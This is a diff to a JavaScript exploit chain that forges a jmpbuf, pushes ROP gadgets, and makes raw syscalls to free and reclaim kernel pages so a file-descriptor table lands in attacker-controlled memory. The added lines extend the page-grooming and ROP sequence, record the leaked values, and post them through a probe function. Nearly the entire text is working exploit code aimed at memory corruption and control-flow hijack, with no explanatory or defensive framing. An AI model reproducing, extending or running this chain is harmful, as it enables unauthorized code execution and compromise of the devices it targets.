@@ -3096,7 +3096,11 @@ return;
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
-    // Free all 48 victim pages, then one dup allocates the active 4096-entry table immediately.
+    // Free both 128-page donors (256 pages), let any deferred page frees
+    // settle for 10 ms, then one dup allocates the active fd table out of the
+    // freshly freed pages.
+    stage_write64(stage_view, p12_ts_off, 0);
+    stage_write64(stage_view, p12_ts_off + 8, 10000000);
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
     p12fdPush(targets.pop_rdi); p12fdPush(p12v_fd);
@@ -3104,6 +3108,16 @@ return;
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x20);
     p12fdPush(targets.store_rax);
+    p12fdPush(targets.pop_rax); p12fdPush(480);
+    p12fdPush(targets.pop_rdi); p12fdPush(p12v2_fd);
+    p12fdPush(targets.pop_rsi); p12fdPush(0);
+    p12fdPush(trampoline);
+    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x30);
+    p12fdPush(targets.store_rax);
+    p12fdPush(targets.pop_rax); p12fdPush(240);
+    p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + p12_ts_off);
+    p12fdPush(targets.pop_rsi); p12fdPush(0);
+    p12fdPush(trampoline);
     p12fdPush(targets.pop_rax); p12fdPush(41);
     p12fdPush(targets.pop_rdi); p12fdPush(p12_shm_fd);
     p12fdPush(trampoline);
@@ -3114,14 +3128,17 @@ return;
     p12fdPush(trampoline);
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF + 0x28);
     p12fdPush(targets.store_rax);
+    // Keep p12v2_fd open so only p12v_fd's low fd is free before pipe2;
+    // otherwise pipe2 takes both low fds and never lands in tgtFd.
     p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + JMPBUF_ORIG);
     p12fdPush(targets.ret); p12fdPush(targets.longjmp_fn);
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdFtBL = stage_view.getUint32(RESULT_OFF + 0x20, true), p12fdFtBH = stage_view.getUint32(RESULT_OFF + 0x24, true);
+    const p12fdFtB2L = stage_view.getUint32(RESULT_OFF + 0x30, true), p12fdFtB2H = stage_view.getUint32(RESULT_OFF + 0x34, true);
     const p12fdClL = stage_view.getUint32(RESULT_OFF + 0x28, true), p12fdClH = stage_view.getUint32(RESULT_OFF + 0x2c, true);
     const p12fdLastBL = stage_view.getUint32(RESULT_OFF, true), p12fdLastBH = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
+    probePost('p12fd-free-reclaim', `g1=0x${hex32(p12fdG1H)}${hex32(p12fdG1L)}|g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}|g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}|ftB=0x${hex32(p12fdFtBH)}${hex32(p12fdFtBL)}|ftB2=0x${hex32(p12fdFtB2H)}${hex32(p12fdFtB2L)}|lastB=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}|clB=0x${hex32(p12fdClH)}${hex32(p12fdClL)}`);
 
     const P12FD_PAY0 = 0x20007ffffffffffn;
     const P12FD_PAY1 = 0x4000000001fffffn;
